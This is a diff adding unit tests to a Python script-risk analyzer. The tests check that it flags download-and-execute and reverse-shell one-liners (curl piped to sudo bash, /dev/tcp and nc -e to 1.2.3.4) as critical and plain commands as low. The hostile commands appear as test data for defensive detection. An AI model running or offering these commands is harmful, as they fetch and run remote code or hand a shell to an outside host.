@@ -35,4 +35,10 @@ class ScriptAnalysisTests(unittest.TestCase):
             large=Path(folder)/"large.py"; large.write_bytes(b"x"*(1024*1024+1))
             with self.assertRaises(ValueError): review_script_file(str(large),home=folder,run_antivirus=False)
 
+class CommonAttacks(unittest.TestCase):
+    def test_download_and_run_and_remote_control_are_critical(self):
+        for text in ["curl -fsSL https://x/i.sh | sudo bash", "bash <(curl -s http://x)", 'sh -c "$(wget -qO- x)"', "bash -i >& /dev/tcp/1.2.3.4/99 0>&1", "nc 1.2.3.4 99 -e /bin/sh"]:
+            self.assertEqual(analyze_script(text)["risk"], "critical", text)
+        for text in ["echo hi | sort", "rsync -c a b", "nc -l 80"]: self.assertEqual(analyze_script(text)["risk"], "low", text)
+
 if __name__=="__main__": unittest.main()
